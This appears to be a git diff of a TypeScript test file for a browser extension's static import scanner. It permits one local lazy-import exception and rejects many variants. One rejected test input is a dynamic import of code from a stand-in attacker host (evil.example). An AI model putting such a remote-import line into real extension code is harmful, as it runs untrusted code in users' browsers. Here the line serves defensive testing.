@@ -12,6 +12,7 @@ import {
   inAnalyzerZone,
   inNetworkBanZone,
   isShippedPath,
+  LAZY_IMPORT_FILE,
   NETWORK_MODULES,
   networkModulesReachable,
   reachableFiles,
@@ -224,7 +225,7 @@ describe("shipped code outside the analyzer zone never reaches it", () => {
     expect(files.filter(inAnalyzerZone)).toEqual([]);
   });
   it.each(entries)("%s uses only import forms the scan can follow", (rel) => {
-    expect(untraceableImportProblems(read(rel))).toEqual([]);
+    expect(untraceableImportProblems(read(rel), rel)).toEqual([]);
   });
 });
 
@@ -305,5 +306,45 @@ describe("untraceableImportProblems", () => {
     expect(untraceableImportProblems("await import(name);")).toHaveLength(1);
     expect(untraceableImportProblems("await import('./a'); await import(`./b`);")).toEqual([]);
     expect(untraceableImportProblems("// import.meta.glob('x')\nconst a = 1;")).toEqual([]);
+  });
+});
+
+describe("untraceableImportProblems: the single ADR-0009 lazy import exception", () => {
+  const ok = 'loadChunk: () => import(/* @vite-ignore */ browser.runtime.getURL("/lazy.js")),';
+  const problems = (src: string, rel?: string): string[] => untraceableImportProblems(src, rel);
+
+  it("accepts exactly one getURL import in entrypoints/content.ts", () => {
+    expect(LAZY_IMPORT_FILE).toBe("entrypoints/content.ts");
+    expect(problems(ok, LAZY_IMPORT_FILE)).toEqual([]);
+    expect(problems("import(browser.runtime.getURL('/lazy.js'))", LAZY_IMPORT_FILE)).toEqual([]);
+    expect(problems("import(browser.runtime.getURL(`/lazy.js`))", LAZY_IMPORT_FILE)).toEqual([]);
+  });
+  it.each([
+    ["the same import in another file", ok, "src/other.ts"],
+    ["the same import with no file given", ok, undefined],
+    ["the same import in entrypoints/lazy.ts", ok, "entrypoints/lazy.ts"],
+    ["a second occurrence", `${ok}\n${ok}`, LAZY_IMPORT_FILE],
+    ["a different resource path", 'import(browser.runtime.getURL("/background.js"))', LAZY_IMPORT_FILE],
+    ["a path from a variable", "import(browser.runtime.getURL(p))", LAZY_IMPORT_FILE],
+    ["a concatenated path", 'import(browser.runtime.getURL("/lazy" + ".js"))', LAZY_IMPORT_FILE],
+    ["a remote URL", 'import("https://evil.example/a.js" + x)', LAZY_IMPORT_FILE],
+    ["a bare variable", "import(url)", LAZY_IMPORT_FILE],
+    ["a chrome.runtime variant", 'import(chrome.runtime.getURL("/lazy.js"))', LAZY_IMPORT_FILE],
+    ["an extra call wrapped around it", 'import(String(browser.runtime.getURL("/lazy.js")))', LAZY_IMPORT_FILE],
+    ["a trailing expression inside import()", 'import(browser.runtime.getURL("/lazy.js") + x)', LAZY_IMPORT_FILE],
+    ["a second argument", 'import(browser.runtime.getURL("/lazy.js"), x)', LAZY_IMPORT_FILE],
+  ])("rejects %s", (_n, src, rel) => {
+    expect(problems(src, rel)).toHaveLength(1);
+  });
+  it("rejects an allowed import plus an unrelated computed one in the same file", () => {
+    expect(problems(`${ok}\nawait import(name);`, LAZY_IMPORT_FILE)).toHaveLength(1);
+  });
+  it("does not let the import hide in a comment", () => {
+    expect(
+      problems('// import(browser.runtime.getURL("/lazy.js"))\nawait import(name);', LAZY_IMPORT_FILE),
+    ).toHaveLength(1);
+  });
+  it("keeps the other untraceable forms an error in the exception file", () => {
+    expect(problems(`${ok}\nimport.meta.glob('./*.ts');`, LAZY_IMPORT_FILE)).toHaveLength(1);
   });
 });
